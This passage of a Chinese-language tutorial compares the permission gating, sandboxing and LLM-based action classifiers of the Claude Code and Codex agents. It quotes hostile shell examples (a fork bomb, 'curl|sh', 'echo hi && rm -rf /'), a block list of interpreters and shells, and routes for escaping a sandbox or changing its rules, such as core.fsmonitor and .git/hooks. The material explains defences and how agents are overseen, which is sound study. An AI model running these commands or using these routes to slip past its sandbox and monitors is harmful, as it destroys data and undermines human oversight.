+    <strong>老规矩，先说这段代码整体在干什么，再拆零件</strong>：<em>「把一条命令（已经被拆成一个个词）拿过来，看第一个词——是 <code>rm</code> 且第二个词是 <code>-f</code> 或 <code>-rf</code>，就算危险；是 <code>sudo</code>，就把 <code>sudo</code> 剥掉、拿剩下的重新判一遍；其余一律不算危险。」</em>
+    整个「危险命令识别」就这么点内容。下面逐块拆——尤其那行 <code>matches!</code>，是个新面孔：
+  </p>
+  <ul>
+    <li>签名 <code>fn is_dangerous_to_call_with_exec(command: &amp;[String]) -&gt; bool</code>：没有 <code>pub</code>，说明它是模块内私有的——出了这个模块就调不到（C++ 里给函数加 <code>static</code> 是同样的效果）；参数 <code>command: &amp;[String]</code> 是<strong>一串字符串的只读视图</strong>——可以就当成「一个字符串数组，只借来看，不拷贝、不能改」（这条命令已经被拆成了词，<code>command[0]</code> 是命令名，后面是参数）；<code>-&gt; bool</code> 返回真假。</li>
+    <li><code>command.first()</code> 取第一个元素、<code>command.get(1)</code> 取下标 1——注意它俩返回的都是 <code>Option</code>（前面见过：「可能有值、也可能没值」），空数组取 first 得到的是 <code>None</code>，而不是越界崩溃。<code>.map(String::as_str)</code> 是「如果里面有值，就把 <code>String</code> 转成 <code>&amp;str</code>（借用视图）」——<code>Option::map</code> 一句话：<em>有值才施加这个函数，没值就把「没值」原样往下传</em>。</li>
+    <li><code>matches!(表达式, 模式)</code> 是 Rust 的一个<strong>宏</strong>——名字带 <code>!</code> 的都是宏，编译期展开、不是普通函数调用。它干的事一句话：<strong>「左边这个值符不符合右边那个模式？符合 <code>true</code>，不符合 <code>false</code>」</strong>，可以理解成「一个只判真假、不取值的迷你 <code>match</code>」，等价于 <code>match 表达式 { 模式 =&gt; true, _ =&gt; false }</code>。</li>
+    <li>模式里的 <code>Some("-f" | "-rf")</code>：外层 <code>Some(...)</code> 要求「这个 <code>Option</code> 里得有值」；内层 <code>"-f" | "-rf"</code> 就是我们<a href="#pipe">早就见过的「或模式」</a>（<code>|</code> 的第二副面孔，前面 <code>Unrestricted | ExternalSandbox</code> 那里第一次登场）——它<em>不是</em>按位或、也<em>不是</em>布尔或，而是模式匹配<em>专用</em>的「二选一」写法。C++ 里最接近的联想还是 <code>switch</code> 里两个 <code>case</code> 落到同一段代码（<code>case A: case B:</code>）。</li>
+  </ul>
+  <p>
+    合起来：<code>Some("rm") =&gt; matches!(...)</code> 判的是<strong>「第一个词是 <code>rm</code>，且第二个词是 <code>-f</code> 或 <code>-rf</code>」</strong>；下一行 <code>Some("sudo") =&gt; is_dangerous_to_call_with_exec(&amp;command[1..])</code> 是「开头若是 <code>sudo</code>，就把它剥掉、拿剩下的部分<em>递归</em>再判一次」（<code>command[1..]</code> 是「从下标 1 到末尾」的切片），所以 <code>sudo rm -rf</code> 也逃不掉；<code>_ =&gt; false</code> 是兜底分支（<code>_</code> 就是 <code>switch</code> 的 <code>default</code>）。
+  </p>
+
+  <p>
+    看清楚：<strong>它只硬编码识别 <code>rm -f</code>/<code>rm -rf</code> 和 <code>sudo</code> 透传</strong>，<code>dd</code>/<code>mkfs</code>/<code>chmod 777</code>/<code>curl|sh</code>/fork bomb（<code>:(){ :|:&amp; };:</code>，一行 shell 函数不停地 fork 自己，几秒内把进程表塞爆、机器卡死）全都不认。这是刻意的设计哲学——「不靠黑名单，靠沙箱兜底」。
+    哲学本身没错（黑名单永远列不全，而且列得越长越让人产生虚假的安全感），但它自己暴露了一个缺口：当 <code>AskForApproval::Never</code> + 沙箱被显式 Disabled/External 时，未识别的危险命令会<strong>直接 Allow</strong>（<code>exec_policy.rs:691</code>）。
+    <em>这正印证了<a href="#conclusion">开头结论框</a>里那句「两层谁也顶替不了谁」：没有沙箱兜底，光靠这么薄的黑名单是不够的——押注沙箱的前提是<strong>沙箱真的在</strong>。</em>
+  </p>
+
+  <h2 id="coupling">耦合处：两层怎么互相让路</h2>
+
+  <p>
+    到这里可以看全页最有意思的部分了。两层不是井水不犯河水——<strong>沙箱开着能关掉策略的弹窗，策略放行能关掉沙箱</strong>。但双向都各留了一条不可逾越的硬边界。这正是「谁也替代不了谁」最硬的证据。
+  </p>
+
+  <h3><span class="tag tag-cc">ClaudeCode</span>：沙箱开 → bash 自动放行</h3>
+  <p>
+    一条 bash 命令决定进沙箱后，<code>autoAllowBashIfSandboxed</code>（<strong>默认 true</strong>）会让它<strong>直接跳过权限弹窗</strong>——安全模型从「问用户」切成了「信任沙箱隔离」。
+    实现是 <code>checkSandboxAutoAllow</code>（<code>bashPermissions.ts:1270-1359</code>，在 <code>:1829-1843</code> 被调用）：沙箱开 + autoAllow 时，若命令没有显式 deny/ask 规则，就直接 <code>allow</code>（原因记为 <code>Auto-allowed with sandbox</code>）。
+  </p>
+  <p>
+    <strong>但让路有底线</strong>：自动放行前仍会<strong>逐子命令</strong>检查有没有显式 deny/ask 规则——防的就是 <code>echo hi &amp;&amp; rm -rf /</code> 这类「把危险命令拼在无害命令后面」的绕过。命中就不放行。<em>让路 ≠ 放弃门禁。</em>
+    <span class="src">bashPermissions.ts:1270-1359,1829-1843 · sandbox-adapter.ts:471</span>
+  </p>
+
+  <h3><span class="tag tag-cx">Codex</span>：全段 Allow → 完全不套沙箱；但含 deny-read 绝不裸跑</h3>
+  <p>
+    Codex 的 orchestrator 在第一次尝试时决定要不要套沙箱（<code>sandbox_override_for_first_attempt</code>）：只有<strong>每一段命令都被显式 <code>Allow</code> 命中</strong>（或模型显式要求 <code>RequireEscalated</code>），才 <code>Skip{bypass_sandbox=true}</code>，第一次就裸跑。但这里有一条<strong>铁律</strong>：
+  </p>
+
+  <pre><code>// core/src/tools/sandboxing.rs:280 — 含 deny-read 就禁止一切裸跑逃逸
+pub(crate) fn unsandboxed_execution_allowed(fs_policy: &amp;FileSystemSandboxPolicy) -&gt; bool {
+    // deny-read 只在沙箱内生效；裸跑会静默泄露被拒文件 → 强制保沙箱
+    !fs_policy.has_denied_read_restrictions()
+}</code></pre>
+
+  <p>
+    先念签名：<code>pub(crate)</code> ＝「只在本 crate（本库）内可见」；参数 <code>fs_policy: &amp;FileSystemSandboxPolicy</code> ≈ <code>const FileSystemSandboxPolicy&amp;</code>；返回 <code>bool</code>。
+    再看那一行函数体：只要 <code>has_denied_read_restrictions()</code> 为真（策略里有「禁止读某某文件」），前面那个 <code>!</code>（逻辑非，和 C++ 完全一样）就让这个函数返回 <code>false</code>——不允许裸跑。
+    <strong>为什么？因为「禁止读文件」这条策略，只有内核沙箱能真正执行</strong>——门禁那层拦不住一个已经在跑的进程去 <code>open</code> 一个文件。裸跑等于把 deny-read 变成一句空话，被禁的文件会被<em>静默</em>读走（连个报错都不会有，这才是最可怕的）。
+    所以哪怕命令被 execpolicy 显式 <code>Allow</code>、哪怕模型显式要求升级权限裸跑，只要策略含 deny-read，就强制保沙箱。<strong>这是「有些策略只有一层能执行」的教科书案例。</strong>
+    <span class="src">core/src/tools/sandboxing.rs:199（default_exec_approval_requirement）,280</span>
+  </p>
+
+  <p>
+    Codex 把整个流程拧成一个闭环，由 <code>ToolOrchestrator::run</code>（<code>orchestrator.rs:137</code>）驱动：
+  </p>
+
+  <figure>
+    <svg viewBox="0 0 800 240" role="img" aria-label="Codex orchestrator 从审批到升级重试的闭环">
+      <defs>
+        <marker id="a4" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+          <path d="M0,0 L10,5 L0,10 z" class="ahead"/>
+        </marker>
+      </defs>
+      <g class="arrow">
+        <path d="M132 62 L166 62" marker-end="url(#a4)"/>
+        <path d="M294 62 L326 62" marker-end="url(#a4)"/>
+        <path d="M474 62 L506 62" marker-end="url(#a4)"/>
+        <path d="M634 62 L666 62" marker-end="url(#a4)"/>
+        <path d="M570 84 L570 132" marker-end="url(#a4)"/>
+        <path class="dashed" d="M430 154 L308 154 Q292 154 292 138 L292 82 Q292 70 304 70 L322 70" marker-end="url(#a4)"/>
+      </g>
+
+      <rect class="box-cx" x="20" y="40" width="112" height="44" rx="6"/>
+      <text class="lbl-cx" x="76" y="66" text-anchor="middle">① 审批</text>
+
+      <rect class="box-cx" x="166" y="40" width="128" height="44" rx="6"/>
+      <text class="lbl-cx" x="230" y="66" text-anchor="middle">② 选沙箱</text>
+
+      <rect class="box-cx" x="326" y="40" width="148" height="44" rx="6"/>
+      <text class="lbl-cx" x="400" y="60" text-anchor="middle">③ SandboxAttempt</text>
+      <text class="cap" x="400" y="76" text-anchor="middle">真的跑</text>
+
+      <rect class="box" x="506" y="40" width="128" height="44" rx="6"/>
+      <text class="lbl" x="570" y="66" text-anchor="middle">④ 被内核拒?</text>
+
+      <rect class="box" x="666" y="40" width="110" height="44" rx="6"/>
+      <text class="lbl" x="721" y="66" text-anchor="middle">完成</text>
+
+      <rect class="box-hi" x="430" y="132" width="200" height="44" rx="6"/>
+      <text class="lbl-hi" x="530" y="152" text-anchor="middle">⑤ 二次审批</text>
+      <text class="lbl-hi" x="530" y="169" text-anchor="middle">→ 升级重试</text>
+
+      <text class="cap" x="650" y="52" text-anchor="middle">否</text>
+      <text class="cap" x="582" y="112" text-anchor="middle">是</text>
+      <text class="cap" x="360" y="208" text-anchor="middle">被拒判定靠 is_likely_sandbox_denied：7 个 stderr 关键词 + SIGSYS 退出码</text>
+    </svg>
+    <figcaption>Codex 把两层拧成一个闭环：先审批、选沙箱、真的跑，被内核拒后二次审批再升级重试（裸跑或保沙箱）。沙箱的「拒绝」反过来触发策略的「再问一次」——两层在这里咬得最紧。</figcaption>
+  </figure>
+
+  <p>
+    第①步审批的默认策略在 <code>default_exec_approval_requirement</code>（<code>sandboxing.rs:199</code>）：<code>Never</code> 不问、<code>OnRequest</code> 只在受限（Restricted）时问、<code>UnlessTrusted</code> 总问。审批的来源是三级：<strong>Hook → Guardian → User</strong>，逐级往上问（路由在 <code>approvals.rs:180</code>，函数名把 approval 拼成了 <code>resolve_tool_apporval</code>，一直没改，成了公共 API 的一部分）。
+  </p>
+  <p>
+    第④步「被内核拒了吗」的判定很朴素，靠字符串启发式 <code>is_likely_sandbox_denied</code>（<code>denial.rs:6</code>）：匹配 stderr 里 7 个关键词（<code>operation not permitted</code> / <code>permission denied</code> / <code>seccomp</code> / <code>landlock</code> 等）+ Linux 的 <code>SIGSYS</code> 退出码（seccomp 杀进程时发的就是这个信号）。这招可能<strong>误判</strong>（命令自己因为别的原因报 permission denied）也可能<strong>漏判</strong>，是个已知软肋。
+  </p>
+  <p>
+    顺带一提，文件补丁（patch）走的是另一条独立的安全评估 <code>assess_patch_safety</code>（<code>core/src/safety.rs:32</code>）——写文件不经过 shell，自然也不该复用 shell 那套判断。
+    <span class="src">orchestrator.rs:137 · sandboxing.rs:199,280 · approvals.rs:180 · denial.rs:6 · safety.rs:32</span>
+  </p>
+
+  <div class="vs">
+    <div class="cc">
+      <h4><span class="tag tag-cc">CC 的耦合方向</span></h4>
+      <p><strong>沙箱 → 策略</strong>：开沙箱后 <code>autoAllowBashIfSandboxed=true</code> 关掉 bash 弹窗。<br>
+      <strong>硬边界</strong>：显式 deny/ask 规则、safetyCheck 仍<em>逐子命令</em>生效——让路不等于放弃门禁。</p>
+    </div>
+    <div class="cx">
+      <h4><span class="tag tag-cx">Codex 的耦合方向</span></h4>
+      <p><strong>策略 → 沙箱</strong>：全段 <code>Allow</code> 则 <code>bypass_sandbox</code> 裸跑。<br>
+      <strong>硬边界</strong>：存在 <code>deny-read</code> 时 <code>unsandboxed_execution_allowed=false</code>，策略再放行也强制保沙箱。</p>
+    </div>
+  </div>
+
+  <div class="key">
+    <span class="l">小结 · 耦合处（这是本页的主结论，只记这一段也行）</span>
+    <strong>两层会互相让路，但让路是有底线的，而且底线的方向正好相反。</strong><br>
+    ① <strong>沙箱开着 → 策略让路</strong>：CC 不再为 bash 弹窗（<code>autoAllowBashIfSandboxed</code> 默认 true）。底线：显式 deny/ask 规则依然<em>逐子命令</em>检查，拼一条 <code>echo hi &amp;&amp; rm -rf /</code> 是混不过去的。<br>
+    ② <strong>策略全放行 → 沙箱让路</strong>：Codex 每一段命令都被 <code>Allow</code> 命中时，第一次执行干脆不套沙箱。底线：只要策略里有一条 <code>deny-read</code>，<em>无论如何都不许裸跑</em>——因为「不许读某个文件」这件事，除了内核沙箱没人执行得了；裸跑会让文件被<em>静默</em>读走，连报错都没有。<br>
+    <strong>这两条底线，就是「谁也替代不了谁」的源码级证明。</strong>
+  </div>
+
+  <div class="note">
+    <strong>换口气：主线到这里就讲完了。</strong>「策略是门禁 / 沙箱是防爆墙 / 两层怎么互相让路」——这三件事你已经拿到手了，本页<em>不会再有新的道理</em>。
+    下面还有五节：AI 审批员、钩子、能被钻的空子、常量表、各自的缺口，外加一张<a href="#glossary">术语随查表</a>。它们的定位是<strong>审计清单和字典</strong>——把两个项目里所有硬编码的数字、保护路径、已知漏洞一条条列全，供你以后查。
+    <strong>第一遍读到这里就收工，完全没问题。</strong>想接着看，就当翻一份「他们到底较真到什么程度」的备忘录——不必再绷着「我得记住」那口劲儿，看到有意思的停一下就行。
+  </div>
+
+  <h2>「用模型当审批员」这一层，两边都有</h2>
+  <p>
+    在规则和弹窗之上，两个项目都尝试再加一层：<strong>用一个 LLM 去判「该不该放行」</strong>。动机很实在——很多判断是语义性的（「这条命令是不是在偷密钥」），规则和正则永远写不全。但两边的成熟度和「你能不能用上」差很多。
+  </p>
+
+  <h3><span class="tag tag-cc">ClaudeCode</span>：两套分类器，外部用户一个都拿不到</h3>
+  <p>
+    <strong>① Auto-mode YOLO classifier</strong>（远程开关 <code>feature('TRANSCRIPT_CLASSIFIER')</code>，就是<a href="#gates">前面讲的那种 gate</a>）：当 <code>mode==='auto'</code> 且判定为 <code>ask</code> 时，不弹窗，改调 AI 判「该不该放行」。流程在 <code>permissions.ts:520-927</code>，按顺序：
+  </p>
+  <ol>
+    <li><strong>有些 safetyCheck 对 auto 免疫</strong>（<code>:532-548</code>）：<code>classifierApprovable</code> 为 false 的（比如前面说的可疑 Windows 路径、跨机 bridge 消息）永远要人工，AI 无权点头。</li>
+    <li><strong>PowerShell 强制人工</strong>（<code>:572-591</code>）：除非开了 <code>POWERSHELL_AUTO_MODE</code>。</li>
+    <li><strong>acceptEdits 快路径</strong>（<code>:600-656</code>）：先试算「如果是 acceptEdits 模式，这个操作会不会被 allow」，会就直接放行、跳过分类器——省一次 API 调用（也就是省钱省延迟）。</li>
+    <li><strong>安全工具白名单快路径</strong>（<code>:660-686</code>）：<code>isAutoModeAllowlistedTool</code> 命中（Read/Grep/Glob/LSP/TodoWrite/Task* 等只读工具，清单在 <code>classifierDecision.ts:56-94</code>）就直接 allow。</li>
+    <li><strong>否则真调分类器</strong> <code>classifyYoloAction</code>（<code>yoloClassifier.ts:1012</code>）。用哪个模型由 <code>getClassifierModel()</code>（<code>yoloClassifier.ts:1334</code>）按优先级决定：环境变量 <code>CLAUDE_CODE_AUTO_MODE_MODEL</code> &gt; GrowthBook 上的远程配置 <code>tengu_auto_mode_config.model</code> &gt; 主循环用的模型。支持两阶段分类（先用快模型 fast，拿不准再上会「思考」的 thinking 模型）。<br>
+    <em>（<code>tengu_</code> 又出现了——再提醒一次：它只是 Claude Code 的内部代号前缀，没有技术含义，看后半截 <code>auto_mode_config</code> 就行。）</em></li>
+  </ol>
+  <p>
+    分类器判 <code>shouldBlock</code> 时，有两种「分类器自己出问题」的情况被单独处理，这部分最见功力：
+  </p>
+  <ul>
+    <li><strong><code>transcriptTooLong</code></strong>（<code>:822-842</code>）：对话历史超出了 <strong>context window</strong>，这是个<em>确定性</em>错误——重试也没用。<br>
+    （<strong>这就是开头提前交代过的那两个词，现在它们终于派上用场了</strong>：<strong>token</strong> ≈ 模型眼里的一个「字」（子词片段），算钱、算长度都按它数；<strong>context window</strong> ＝ 一次请求最多能塞多少 token 的硬上限，就是那个固定大小的 buffer。所以「transcript 太长」的意思很实在：<em>这次对话记录已经装不进那个 buffer 了</em>——重试一百次也还是装不进，所以代码把它当成「确定性错误」，压根不重试。细讲见 <a href="../foundations/f2-how-llm-is-called.html">前置2</a>。）<br>
+    处理方式：headless 模式直接 abort；交互模式回退到人工弹窗。</li>
+    <li><strong><code>unavailable</code></strong>（<code>:845-876</code>，API 调不通）：这时去查 GrowthBook 上的那个 gate <code>tengu_iron_gate_closed</code>——<strong>默认 true = fail closed（宁可错拒，绝不错放）</strong>，直接拒绝；设成 false 则 fail open，回退人工。这个 gate 的值每 30 分钟从服务器刷新一次：<code>CLASSIFIER_FAIL_CLOSED_REFRESH_MS = 30*60*1000</code>（<code>permissions.ts:107</code>）。<br>
+    <em>把<a href="#gates">远程开关那一节</a>串起来读就很清楚了：GrowthBook 是那个远程开关平台，<code>tengu_</code> 是 Claude Code 的代号前缀，<code>iron_gate_closed</code>（铁闸关闭）说的就是 fail-closed 这档要不要开着——「AI 审批员挂了怎么办？默认当作拒绝」，而且这个默认<strong>官方能从服务器远程改</strong>，不用你升级。「安全组件挂了就当拒绝」是教科书式的正确默认。</em></li>
+  </ul>
+
+  <p>
+    <strong>② Bash prompt classifier</strong>（远程开关 <code>feature('BASH_CLASSIFIER')</code>）：在 <code>bashToolHasPermission</code> 里（<code>bashPermissions.ts:1856-1971</code>），用 <strong>Haiku</strong> 并行跑 deny / ask 两个「提示词规则」分类器——支持你写 <code>Bash(prompt: 别让它推送到 main 分支)</code> 这种<em>自然语言规则</em>。
+    （Anthropic 的模型按能力分三档：Opus 最强最贵、Sonnet 居中、Haiku 最小最快最便宜。这里挑最小的 Haiku，因为只是跑个轻量的「危不危险」判断，图的就是快和省。）
+  </p>
+  <p>
+    <strong>但注意一件很重要的事：这两套在外部构建里都拿不到</strong>（回忆<a href="#gates">前面说的 ant-only</a>）。<code>src/utils/permissions/bashClassifier.ts</code> 在外部构建里是<strong>纯 stub（空壳）</strong>——<code>isClassifierPermissionsEnabled()</code> 恒返回 <code>false</code>（<code>bashClassifier.ts:24-26</code>），<code>classifyBashCommand</code> 恒返回 <code>{matches:false}</code>。<code>TRANSCRIPT_CLASSIFIER</code> / auto 模式也是 ant-only。
+    <em>所以外部用户拿到的，就是「规则 + 弹窗」这实打实的两层，没有 AI 分类器那层。</em>
+    <span class="src">permissions.ts:107,520-927 · yoloClassifier.ts:1012,1334 · classifierDecision.ts:56-98 · bashClassifier.ts:24-53 · bashPermissions.ts:1856-1971</span>
+  </p>
+
+  <h4>拒绝限流：防止 AI 审批员把 agent 卡死在原地</h4>
+  <p>
+    用 AI 当审批员有个新问题：<strong>它可能一直拒</strong>。模型试一次被拒、换个写法再试、又被拒……无限空转，烧钱又不出活。CC 用一组硬上限<strong>熔断</strong>（熔断 ＝ 电路里的保险丝：出问题就干脆把这条路断开，不让它继续烧；软件里指「连续失败到某个阈值就停止重试、走别的路」）：
+  </p>
+
+  <pre><code>// src/utils/permissions/denialTracking.ts:12
+export const DENIAL_LIMITS = {
+  maxConsecutive: 3,   // 连续被拒 3 次
+  maxTotal: 20,        // 或整个 session 累计被拒 20 次
+} as const</code></pre>
+
+  <p>
+    <code>shouldFallbackToPrompting</code>（<code>denialTracking.ts:40</code>）一旦发现连续拒绝 ≥3 或总拒绝 ≥20，就触发 <code>handleDenialLimitExceeded</code>（<code>permissions.ts:984-1058</code>）：
+    <strong>headless 模式直接 <code>throw AbortError</code></strong>（理由写着「too many classifier denials」——无人值守时与其空转，不如干脆停下来等人）；<strong>交互模式则回退到弹窗</strong>，把决定权交还给你复核。命中 total 上限后计数会清零（<code>:1034-1040</code>），给一次重新开始的机会。
+    这两条数字（3 / 20）就是「AI 审批员能自作主张多久」的实际边界。
+    <span class="src">denialTracking.ts:12-45 · permissions.ts:984-1058</span>
+  </p>
+
+  <h4>危险规则剥离：防止用户自己给分类器开后门</h4>
+  <p>
+    还有一个很有意思的攻防细节。假设你在配置里写了一条 <code>Bash(python:*)</code>（「所有 python 命令都自动放行」）——听起来人畜无害，但它等于给模型开了一条<strong>万能通道</strong>：任何操作都能写成一小段 Python 脚本跑掉，AI 分类器根本没机会看到「真正在做什么」。
+    所以 CC 在进入 auto 模式时，会主动<strong>剥离这类危险的 allow 规则</strong>。危险的定义写在一张表里：
+  </p>
+
+  <pre><code>// src/utils/permissions/dangerousPatterns.ts:18
+export const CROSS_PLATFORM_CODE_EXEC = [
+  'python','python3','python2','node','deno','tsx','ruby','perl','php','lua',
+  'npx','bunx','npm run','yarn run','pnpm run','bun run',
+  'bash','sh','ssh',
+] as const
+// DANGEROUS_BASH_PATTERNS 再加 zsh/fish/eval/exec/env/xargs/sudo（:44-80）
+// ant 内部构建还额外加 git/curl/wget/gh/kubectl/aws/gcloud...</code></pre>
+
+  <p>
+    共同点一目了然：<strong>这些命令全都是「能把任意代码递进去执行」的入口</strong>——解释器（python/node/ruby）、包管理器的 run 脚本、shell 本身、远程执行（ssh）。放行任何一个，等于放行一切。
+    <code>isDangerousBashPermission</code>（<code>permissionSetup.ts:94-147</code>）判断一条规则危不危险：整工具 allow（裸 <code>Bash</code> 或 <code>Bash(*)</code>）、或者 <code>python:*</code> / <code>python*</code> / <code>python -*</code> 这类解释器前缀，都算。
+    <code>stripDangerousPermissionsForAutoMode</code>（<code>:510-553</code>）在进 auto 模式时把这些规则<strong>暂存并移除</strong>（存进 <code>strippedDangerousRules</code>），退出 auto 时再 <code>restoreDangerousPermissions</code> 还回去——<em>不是删掉，是临时收走</em>。PowerShell 同理（<code>isDangerousPowerShellPermission</code> @ <code>:157-199</code>，认 <code>iex</code> / <code>invoke-expression</code> / <code>start-process</code> 这些 <strong>cmdlet</strong>——cmdlet 就是 PowerShell 里的内置命令）。
+    <span class="src">dangerousPatterns.ts:18-80 · permissionSetup.ts:94-147,157-199,510-553</span>
+  </p>
+
+  <h3><span class="tag tag-cx">Codex</span>：Guardian，仓库里就有</h3>
+  <p>
+    Codex 的对应物叫 <strong>Guardian</strong>（<code>core/src/guardian/mod.rs:47</code>），而且它<em>就在开源仓库里</em>，不是内部特供。
+    最值得一看的是 <code>core/src/guardian/policy.md</code>——那是一份写给「审批 LLM」的完整风险分级 prompt，把风险分成<strong>五类</strong>：数据外泄 / 凭据探测 / 持久性安全削弱 / 破坏性操作 / 低风险。
+    护栏也和 CC 神似：<strong>90 秒超时</strong>（审批员想太久就不等了）+ <strong>每轮最多 3 次连续拒绝就熔断</strong>（和 CC 的 <code>maxConsecutive: 3</code> 撞了个正着——两个团队独立摸到了同一个数字）。
+    <span class="src">core/src/guardian/mod.rs:47 · core/src/guardian/policy.md</span>
+  </p>
+
+  <h2>钩子（Hook）与权限的交互：最外层可编程的策略点</h2>
+  <div class="note">
+    <strong>先对齐词义（呼应前面那次提醒）：</strong>这一节说的「钩子（Hook）」，指的是<em>用户自己在配置里挂上</em>的、在工具执行前被叫起来的<strong>拦截点</strong>（<code>PreToolUse</code> / <code>PermissionRequest</code>）——它和十步管线入口那个 <code>useCanUseTool</code>「React hook」<strong>是两码事</strong>，只是中英文都恰好叫「钩子 / hook」。
+  </div>
+  <p>
+    工具执行前，<code>checkPermissionsAndCallTool</code>（<code>toolExecution.ts:599</code>）会先跑 <code>runPreToolUseHooks</code>（<code>:800-862</code>）。钩子能返回 <code>allow</code>/<code>deny</code>/<code>ask</code>/<code>passthrough</code>（解析在 <code>hooks.ts:553-616</code> 的 <code>hookSpecificOutput.permissionDecision</code>）。然后 <code>resolveHookPermissionDecision</code>（<code>toolHooks.ts:332-419</code>）裁决：
+  </p>
+  <ul>
+    <li>钩子 <strong>allow</strong> + 工具需要用户交互（或 <code>requireCanUseTool</code>）→ 仍然走完整的 <code>canUseTool</code>。</li>
+    <li>钩子 <strong>allow</strong>（其它情况）→ 仍要跑一遍 <code>checkRuleBasedPermissions</code>（前面说过的 bypass-immune 子集）——<strong>deny 规则能覆盖钩子的放行</strong>（<code>toolHooks.ts:386-391</code>），ask 规则依然要求弹窗。</li>
+    <li>钩子 <strong>deny</strong> → 直接拒。</li>
+    <li>钩子 <strong>ask / 无决策</strong> → 走正常流程，钩子的 ask message 作为 <code>forceDecision</code> 传下去。</li>
+  </ul>
+  <p>
+    所以钩子是<strong>最外层可编程的策略点</strong>——用户能用它<em>完全接管</em>权限判定：判决逻辑由你自己写一段程序说了算，甚至可以去问外部系统。
+    比如接公司的审批系统（「这个动作得让值班的人在群里点个头」），或者接 <strong>LDAP</strong>——那是企业里存「谁是谁、谁属于哪个组、谁有什么权限」的<em>目录服务</em>，公司的统一登录、内部通讯录背后一般就是它；「接 LDAP」的意思就是：钩子里先去问一句公司的账号系统「当前这个人在不在运维组里」，在就放行，不在就拒。
+    但它<em>依然</em>覆盖不了硬 deny。
+    <em>又一次印证了贯穿全页的那条设计：写死的硬规矩，永远排在「可编程的逻辑」之前。</em>
+    <span class="src">toolExecution.ts:599-995 · toolHooks.ts:332-419 · hooks.ts:553-616,2823-2854</span>
+  </p>
+
+  <h2>能被钻的空子，和钻不透的墙</h2>
+  <p>
+    这一节要用到两个词，先各花一句话说清楚，免得它们像黑话一样砸过来：
+  </p>
+  <ul>
+    <li><strong>逃逸面</strong>（「沙箱<em>逃逸</em>」+「攻击<em>面</em>」拼出来的说法）：<em>所有可能让一个被关住的动作溜到笼子外面去的薄弱点，加在一起，就叫逃逸面。</em>它不是某一个具体的洞，而是<strong>一张「可能被钻的空子」的清单</strong>。清单越短，系统越结实。下面这张表就是在数这张清单。</li>
+    <li><strong>硬不变量（hard invariant）</strong>：<em>不管怎么配置、怎么绕、开了多少个「万能开关」，都必然成立的性质。</em>「不变量」这个词平时也常用——一个类无论被怎么调用，它内部的数据都得始终满足某个条件，那叫类不变量（class invariant）；这里是同一个意思，只不过守的不是数据一致性，而是安全边界。本页最硬的两条不变量前面都已经出现过：「deny 规则穿透 bypass」和「含 deny-read 就绝不裸跑」。</li>
+  </ul>
+  <p>
+    下表左边一列是<strong>攻击者会盯上的地方</strong>，右边两列是两个项目各自在那儿钉了什么钉子。它们防的其实是同一类东西——<strong>元数据攻击</strong>：不直接搞破坏，而是<em>偷偷改掉「规则本身」，让下一次操作变得合法</em>。比如改 <code>settings.json</code> 给自己放权、往 <code>.git/hooks</code> 里塞一个脚本等你下次 <code>git commit</code> 时自动跑。这类护栏成本极低、回报极高，是最值得抄的部分。
+  </p>
+
+  <div class="tw">
+    <table>
+      <thead>
+        <tr><th>保护对象</th><th><span class="tag tag-cc">ClaudeCode</span></th><th><span class="tag tag-cx">Codex</span></th></tr>
+      </thead>
+      <tbody>
+        <tr><td>配置文件</td><td>沙箱<strong>始终 denyWrite 所有 <code>settings.json</code></strong>（防改配置放权自己）</td><td>受保护 metadata 目录默认只读（见下）</td></tr>
+        <tr><td>git 元数据</td><td>bare repo 文件（HEAD/objects/refs/hooks/config）denyWrite，防 <code>core.fsmonitor</code> 逃逸；命令结束还 scrub 掉 bwrap 留的 0 字节幽灵 dotfile</td><td><code>PROTECTED_METADATA_PATH_NAMES = [".git", ".agents", ".codex"]</code>，即使父目录可写也默认只读</td></tr>
+        <tr><td>尚不存在的敏感目录</td><td>—</td><td><strong>inotify 线程</strong>实时监控父目录 <code>IN_CREATE</code>，agent 一创建 <code>.git</code>/<code>.codex</code> 就删掉并把退出码改成 1（防「首次创建绕过」）</td></tr>
+        <tr><td>敏感文件/目录</td><td><code>DANGEROUS_FILES</code>（.bashrc/.gitconfig/.zshrc/.mcp.json/.claude.json）+ <code>DANGEROUS_DIRECTORIES</code>（.git/.vscode/.idea/.claude），在 safetyCheck 里对 bypass 免疫</td><td>（靠三个 metadata 目录 + 前缀匹配的默认 Deny 兜）</td></tr>
+        <tr><td>危险 allow 规则</td><td>auto 模式下 <code>stripDangerousPermissionsForAutoMode</code> 剥离 <code>Bash(python:*)</code>/<code>Bash(*)</code> 这类「能跑任意代码」的规则（退出 auto 再恢复）</td><td>—（靠沙箱兜底）</td></tr>
+        <tr><td>bypass 总开关</td><td>远程 kill switch：Statsig gate <code>tengu_disable_bypass_permissions_mode</code> 命中则整个 session 禁用 bypass</td><td>Granular 的 5 个开关，某个 false = 该类请求自动拒</td></tr>
+        <tr><td>路径归一化</td><td>symlink 解析 + 小写归一（防 <code>.cLauDe/Settings.locaL.json</code>）+ NFC 归一（Unicode 规范化：同一个字符可能有好几种编码写法，先统一成一种再比）+ Windows 可疑路径模式（NTFS 流 / 8.3 名 / DOS 设备名 / UNC）</td><td>前缀匹配前先 <code>resolve_candidate_path</code> 归一</td></tr>
+        <tr><td>沙箱启动器防劫持</td><td>（在外部包内）</td><td>硬编码 <code>/usr/bin/sandbox-exec</code> 全路径，防 PATH 注入劫持沙箱启动器</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <span class="src">cc: sandbox-adapter.ts:230-280 · filesystem.ts:57-79,560-665 · permissionSetup.ts:510-553,1265 · bypassPermissionsKillswitch.ts:19-47 · cx: permissions.rs:23-28 · linux_run_main.rs:549 · seatbelt.rs</span>
+
+  <div class="note">
+    <strong>表里那个「远程 kill switch」，就是<a href="#gates">前面讲的 gate</a> 最硬气的一个用法。</strong>把之前的碎片拼起来：<code>tengu_disable_bypass_permissions_mode</code> 是一个挂在 Statsig（那家第三方功能开关平台）上的远程开关，<code>tengu</code> 只是 Claude Code 的内部代号前缀、没有别的含义，后半截 <code>disable_bypass_permissions_mode</code> 才是正事——「把 bypass 模式禁掉」。
+    官方在自己后台一拨，你的客户端下次读到这个 gate 是「开」，<code>permissionSetup.ts:1265</code> 查到它、<code>bypassPermissionsKillswitch.ts:19-47</code> 就把整个 session 的 bypass 模式当场作废——<strong>不需要你升级版本，也不问你同不同意</strong>。
+    这是一条很值得抄的设计：<em>凡是连你自己都觉得危险的功能，都该留一个能从远端一票掐死的开关。</em>真出了安全事故，你不可能等所有用户升级。
